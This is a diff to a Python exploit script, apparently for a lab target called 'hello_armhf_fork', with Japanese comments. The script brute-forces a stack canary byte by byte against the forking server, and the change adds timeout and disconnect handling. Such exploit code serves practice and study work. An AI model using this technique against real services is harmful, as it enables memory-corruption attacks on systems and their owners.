@@ -23,12 +23,16 @@ BUF = 64
 def run() -> bool:
     io = spawn("hello_armhf_fork")
 
-    def send(payload: bytes) -> bytes:
+    def send(payload: bytes):
+        """判定行を返す。時間切れ・切断は None（「外れ」と混ぜない）。"""
         io.send(len(payload).to_bytes(2, "little") + payload)
         while True:
-            line = io.recvline(timeout=3)
+            try:
+                line = io.recvline(timeout=15)
+            except EOFError:
+                return None
             if not line:
-                return b""
+                return None
             if line.startswith((b"child signal", b"child exit")):
                 return line.strip()
 
@@ -37,7 +41,12 @@ def run() -> bool:
     for pos in range(3):
         hit = None
         for guess in range(256):
-            if send(b"A" * BUF + known + bytes([guess])) == b"child exit 0":
+            ans = send(b"A" * BUF + known + bytes([guess]))
+            if ans is None:
+                log.failure("fork サーバが応答しない（時間切れ／切断）")
+                io.close()
+                return False
+            if ans == b"child exit 0":
                 hit = guess
                 tries.append(guess + 1)
                 break
